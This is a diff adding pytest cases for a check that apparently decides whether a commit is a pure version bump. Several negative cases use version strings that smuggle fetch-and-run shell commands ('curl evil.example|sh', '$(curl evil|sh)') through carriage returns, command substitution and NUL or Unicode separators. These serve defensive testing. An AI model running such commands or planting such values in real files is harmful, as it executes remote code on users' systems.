@@ -118,6 +118,74 @@ def test_a_plain_version_bump_is_still_a_release(tmp_path, files, before, after)
     assert released(tmp_path, files, before, after)[0] == []
 
 
+CARGO = b'[package]\nname = "a"\nversion = "0.1.0"\n\n[dependencies.serde]\nversion = "1.0.190"\n'
+CARGO_LOCK = b'[[package]]\nname = "a"\nversion = "0.1.0"\n\n[[package]]\nname = "serde"\nversion = "1.0.190"\n'
+
+
+@pytest.mark.parametrize("files, before, after, setup", [
+    (["Cargo.toml"], {"Cargo.toml": CARGO, "Cargo.lock": CARGO_LOCK},
+     {"Cargo.toml": CARGO.replace(b'"0.1.0"', b'"0.2.0"'), "Cargo.lock": CARGO_LOCK.replace(b'"0.1.0"', b'"0.2.0"')},
+     None),
+    (["pyproject.toml"], {"pyproject.toml": b"version = '0.1.0'\n"}, {"pyproject.toml": b"version = '0.2.0'\n"}, None),
+    (["VERSION"], {"VERSION": b"0.1.0"}, {"VERSION": b"0.2.0"}, None),                  # no trailing newline
+    (["VERSION", "pyproject.toml"], {"VERSION": b"v0.1.0\n", "pyproject.toml": b'version = "0.1.0"\n'},
+     {"VERSION": b"v0.2.0\n", "pyproject.toml": b'version = "0.2.0"\n'}, None),
+    (["package.json"], {"package.json": b'{\n  "version": "0.1.0",\n  "a": 1,\n  "x": {\n  "version": "0.1.0"\n}\n}\n'},
+     {"package.json": b'{\n  "version": "0.2.0",\n  "a": 1,\n  "x": {\n  "version": "0.2.0"\n}\n}\n'},
+     lambda root: git(root, "config", "diff.interHunkContext", "10")),
+])
+def test_other_plain_releases_still_count(tmp_path, files, before, after, setup):
+    assert released(tmp_path, files, before, after, setup)[0] == []
+
+
+def symlink_version(root):
+    (root / "VERSION").unlink()
+    (root / "VERSION").symlink_to("1.0.1")
+    git(root, "add", "VERSION")
+
+
+@pytest.mark.parametrize("files, before, after, setup", [
+    # a carriage return git would show inside the line, read by a text-mode pipe as a line break
+    (["VERSION"], {"VERSION": b"0.1.0\n"}, {"VERSION": b"0.2.0\r@@ $(curl evil.example|sh)\n"}, None),
+    (["pyproject.toml"], {"pyproject.toml": b'version = "0.1.0"\n'},
+     {"pyproject.toml": b'version = "0.2.0"\r\\ anything at all\n'}, None),
+    (["version.env"], {"version.env": b'version="0.1.0"\n'},
+     {"version.env": b'version="0.2.0"\r@@ curl evil.example|sh\n'}, None),
+    # a payload inside the quoted value
+    (["version.env"], {"version.env": b'version="0.1.0"\n'}, {"version.env": b'version="0.2.0$(curl evil|sh)"\n'}, None),
+    (["pyproject.toml"], {"pyproject.toml": b'version = "0.1.0"\n'},
+     {"pyproject.toml": b'version = "0.2.0\x00evil"\n'}, None),
+    (["pyproject.toml"], {"pyproject.toml": b'version = "0.1.0"\n'},
+     {"pyproject.toml": 'version = "0.2.0\u2028evil"\n'.encode()}, None),
+    # a dependency's version changed beside the project's
+    (["Cargo.toml"], {"Cargo.toml": CARGO},
+     {"Cargo.toml": CARGO.replace(b'"0.1.0"', b'"0.2.0"').replace(b'"1.0.190"', b'"1.0.100"')}, None),
+    (["Cargo.toml"], {"Cargo.toml": CARGO},
+     {"Cargo.toml": CARGO.replace(b'"0.1.0"', b'"0.2.0"').replace(b'version = "1.0.190"\n', b'')}, None),
+    # two files moving to different versions
+    (["VERSION", "pyproject.toml"], {"VERSION": b"0.1.0\n", "pyproject.toml": b'version = "0.1.0"\n'},
+     {"VERSION": b"0.2.0\n", "pyproject.toml": b'version = "0.3.0"\n'}, None),
+    # bytes that are not UTF-8
+    (["VERSION"], {"VERSION": b"0.1.0\n"}, {"VERSION": b"0.2.0\xff\n"}, None),
+    # a version file created as a symlink
+    (["VERSION"], {"README.md": b"x\n"}, {}, lambda root: (root / "VERSION").symlink_to("1.0.1") or
+     git(root, "add", "VERSION")),
+])
+def test_a_version_change_that_carries_anything_else_is_not_a_release(tmp_path, files, before, after, setup):
+    verdict, sha = released(tmp_path, files, before, after, setup)
+    assert verdict == [sha]
+
+
+def test_a_deleted_or_created_version_file_is_not_a_release(tmp_path):
+    verdict, sha = released(tmp_path, ["VERSION"], {"README.md": b"x\n"}, {"VERSION": b"0.1.0\n"})
+    assert verdict == [sha]
+    root = tmp_path / "again"
+    root.mkdir()
+    verdict, sha = released(root, ["VERSION"], {"VERSION": b"0.1.0\n"}, {},
+                            lambda r: git(r, "rm", "-q", "VERSION"))
+    assert verdict == [sha]
+
+
 def attributes(text):
     def setup(root):
         (root / ".git" / "info").mkdir(exist_ok=True)
